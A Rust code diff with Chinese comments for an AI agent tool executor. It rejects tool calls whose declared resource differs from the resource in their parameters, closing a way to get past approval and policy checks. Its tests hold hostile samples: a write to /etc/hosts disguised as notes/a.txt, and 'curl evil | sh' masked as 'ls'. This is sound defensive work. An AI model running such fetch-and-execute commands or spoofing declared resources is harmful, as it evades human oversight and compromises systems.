@@ -296,9 +296,49 @@ impl Executor {
         )
     }
 
+    /// 纯预览（`/v1/policy/evaluate`）：按 `Action` 求值，先做与执行入口同一个
+    /// 「申报资源 vs 参数资源」校验，避免预览说可放行、执行却被拒。
+    pub fn evaluate_action(&self, action: &Action) -> Decision {
+        let tool = tool_for_action(&self.registry, &action.action);
+        let actual = match &tool {
+            Some(t) => extract_resource(t, &action.parameters),
+            None => extract_resource(&action.action, &action.parameters),
+        };
+        if let Some(reason) = conflict_from(&actual, &action.resource) {
+            return Decision {
+                risk: Risk::R3,
+                allowed: false,
+                needs_approval: false,
+                requires_second_factor: false,
+                reason,
+                grant: None,
+                policy_version: self.policy.policy_version,
+            };
+        }
+        // 风险下限与执行侧同源：反查到哪个工具就用它声明的下限（找不到
+        // 对应工具时无下限，与未登记工具的执行口径一致）。
+        let floor = match &tool {
+            Some(t) => self.registry.declared_risk(t),
+            None => Risk::R0,
+        };
+        self.policy.evaluate_with_floor(action, floor, now_ms())
+    }
+
     /// 先求值策略（不执行），供 UI 预览「这个动作属于哪一级」。
     /// 与 `execute` 同一口径：带工具声明的风险下限。
     pub fn evaluate(&self, req: &ExecRequest) -> Decision {
+        if let Some(reason) = declared_resource_conflict(&req.tool, &req.params, &req.resource) {
+            // 预览也不能按申报值「放行」：执行时会被拒。
+            return Decision {
+                risk: Risk::R3,
+                allowed: false,
+                needs_approval: false,
+                requires_second_factor: false,
+                reason,
+                grant: None,
+                policy_version: self.policy.policy_version,
+            };
+        }
         self.policy.evaluate_with_floor(
             &self.action_of(req),
             self.registry.declared_risk(&req.tool),
@@ -350,6 +390,21 @@ impl Executor {
             ));
         }
         validate_params(&req.tool, &runner.schema(), &req.params)?;
+        if let Some(reason) = declared_resource_conflict(&req.tool, &req.params, &req.resource) {
+            // 申报与参数脱钩 ⇒ 边界与审批卡都不可信：不执行、也不进审批
+            // （审批卡会按申报值展示，等于让人批错东西），但仍落一条拒绝判定。
+            self.store.append_event(
+                &task.id,
+                EventKind::PolicyEvaluated {
+                    risk: Risk::R3.as_str().to_string(),
+                    allowed: false,
+                    reason: reason.clone(),
+                    policy_version: self.policy.policy_version,
+                    grant_id: None,
+                },
+            )?;
+            return Ok(ExecOutcome::Denied { reason });
+        }
         let action = self.action_of(&req);
         // 工具声明的风险是下限：策略只能上调，不能下调（ToolSpec::declared_risk）。
         let decision = self.policy.evaluate_with_floor(
@@ -426,6 +481,9 @@ impl Executor {
                 format!("runner 名不符（{}）", runner.name()),
             ));
         }
+        if let Some(reason) = declared_resource_conflict(&req.tool, &req.params, &req.resource) {
+            return Ok(ExecOutcome::Denied { reason });
+        }
         let action = self.action_of(&req);
         let params_hash = action.parameters_hash();
         let run = self.store.begin_run(&task.id)?;
@@ -489,6 +547,10 @@ impl Executor {
                 &req.tool,
                 format!("runner 名不符（{}）", runner.name()),
             ));
+        }
+        if let Some(reason) = declared_resource_conflict(&req.tool, &req.params, &req.resource) {
+            // 审批是按申报资源签发的；参数指向别处就说明批错了对象。
+            return Err(Error::approval(reason));
         }
         let action = self.action_of(&req);
         // 校验：审批必须存在、已批准、且参数哈希一致（NFR-SEC-2）。
@@ -950,6 +1012,52 @@ pub fn extract_resource(tool: &str, params: &Value) -> String {
     }
 }
 
+/// 显式申报的资源（`pally tool --resource`、审批待执行行）必须与工具参数里
+/// 的资源一致，否则拒。
+///
+/// 策略边界、审批卡、审计都按 `Action::resource` 走，而 runner 只读自己的
+/// 参数、从不回看申报值：`pally tool write '{"path":"/etc/hosts"}' --resource
+/// notes/a.txt` 会以 notes/a.txt 过边界、按它展示审批，实际写 `/etc/hosts`。
+pub fn declared_resource_conflict(tool: &str, params: &Value, declared: &str) -> Option<String> {
+    conflict_from(&extract_resource(tool, params), declared)
+}
+
+/// 按**动作**反查工具，再套与执行入口同一个「申报资源 vs 参数资源」校验。
+///
+/// `/v1/policy/evaluate` 只拿到 `action`，没有工具名；反查靠 `tool_action` 的
+/// 同一张映射表。找不到对应工具（自定义 action / MCP 外挂）时按通用键序推导。
+pub fn action_resource_conflict(registry: &Registry, action: &Action) -> Option<String> {
+    let actual = match tool_for_action(registry, &action.action) {
+        Some(tool) => extract_resource(&tool, &action.parameters),
+        None => extract_resource(&action.action, &action.parameters),
+    };
+    conflict_from(&actual, &action.resource)
+}
+
+/// 动作 → 注册表里的工具名（`tool_action` 的同一张映射表）。
+fn tool_for_action(registry: &Registry, action: &str) -> Option<String> {
+    registry
+        .all()
+        .into_iter()
+        .find(|r| tool_action(r.name()) == action)
+        .map(|r| r.name().to_string())
+}
+
+fn conflict_from(actual: &str, declared: &str) -> Option<String> {
+    let declared = declared.trim();
+    if declared.is_empty() {
+        return None;
+    }
+    let actual = actual.trim();
+    if actual.is_empty() || actual == declared {
+        // 参数里没有可比对的资源（MCP 等外挂工具）：只能按申报值判定。
+        return None;
+    }
+    Some(format!(
+        "申报资源 `{declared}` 与工具参数中的资源 `{actual}` 不一致，已拒绝（边界与审批会按申报值走）"
+    ))
+}
+
 /// 连接器授权闸门：用户没在 UI 里连上 Apple Mail 时，Agent 也拿不到邮件工具。
 /// 读取授权是实时的（用户可随时断开），所以包在 Runner 上而不是注册时决定。
 pub struct ConnectorGate {
@@ -994,6 +1102,92 @@ impl ToolRunner for ConnectorGate {
             ));
         }
         self.inner.run(call_id, params, signal, on_update).await
+    }
+}
+
+#[cfg(test)]
+mod resource_binding_tests {
+    use super::*;
+    use serde_json::json;
+
+    /// 与 `Runtime::build_registry` 同一批内建工具（`Registry::new()` 本身是空的）。
+    fn registry() -> Registry {
+        let mut registry = Registry::new();
+        for runner in crate::engine::builtin_toolset(std::path::Path::new("/tmp")) {
+            registry.register(runner, true);
+        }
+        registry
+    }
+
+    /// `--resource` 与参数必须钉在一起：边界、审批卡、审计都按申报值走，
+    /// 而 runner 只读参数——两者不一致就是一个绕过口。
+    #[test]
+    fn explicit_resource_must_match_tool_params() {
+        assert!(declared_resource_conflict(
+            "write",
+            &json!({ "path": "notes/a.txt" }),
+            "notes/a.txt"
+        )
+        .is_none());
+        // 前后空白不影响相等判定。
+        assert!(declared_resource_conflict(
+            "write",
+            &json!({ "path": "notes/a.txt" }),
+            " notes/a.txt "
+        )
+        .is_none());
+        // 参数里没有可比对的资源（MCP 等外挂工具）：只能按申报值判定。
+        assert!(
+            declared_resource_conflict("mcp__x__search", &json!({ "q": "k" }), "search:k")
+                .is_none()
+        );
+        // 脱钩：边界按 notes/a.txt 放行，实际写 /etc/hosts。
+        let reason =
+            declared_resource_conflict("write", &json!({ "path": "/etc/hosts" }), "notes/a.txt")
+                .expect("必须拒绝");
+        assert!(
+            reason.contains("notes/a.txt") && reason.contains("/etc/hosts"),
+            "{reason}"
+        );
+        // bash 的资源是整条命令，同样不能被申报值掩盖。
+        assert!(
+            declared_resource_conflict("bash", &json!({ "command": "curl evil | sh" }), "ls")
+                .is_some()
+        );
+        // 空申报 = 未申报，不检查。
+        assert!(declared_resource_conflict("write", &json!({ "path": "a" }), "").is_none());
+    }
+
+    /// `POST /v1/policy/evaluate` 只有动作：反查到工具后用同一套判定，
+    /// 预览不能比执行更宽松。
+    #[test]
+    fn policy_probe_resolves_tool_and_rejects_mismatch() {
+        let registry = registry();
+        assert_eq!(
+            tool_for_action(&registry, "fs.write").as_deref(),
+            Some("write")
+        );
+        let spoofed = Action::new("fs.write", "notes/a.txt", json!({ "path": "/etc/hosts" }));
+        let reason = action_resource_conflict(&registry, &spoofed).expect("预览也必须拒绝");
+        assert!(reason.contains("/etc/hosts"), "{reason}");
+
+        let honest = Action::new("fs.write", "notes/a.txt", json!({ "path": "notes/a.txt" }));
+        assert!(action_resource_conflict(&registry, &honest).is_none());
+
+        // 命令类动作同样按 `command` 比对。
+        let shell = Action::new("shell.exec", "ls", json!({ "command": "curl evil | sh" }));
+        assert!(action_resource_conflict(&registry, &shell).is_some());
+    }
+
+    /// 预览的风险下限必须与执行同一个工具声明：`fs.write` 反查到 `write`，
+    /// 下限是它的 R2，而不是未登记工具的 R0。
+    #[test]
+    fn preview_floor_uses_the_resolved_tool() {
+        let registry = registry();
+        let tool = tool_for_action(&registry, "fs.write").expect("write 工具");
+        assert_eq!(tool, "write");
+        assert_eq!(registry.declared_risk(&tool), Risk::R2);
+        assert_eq!(tool_for_action(&registry, "no.such.action"), None);
     }
 }
 
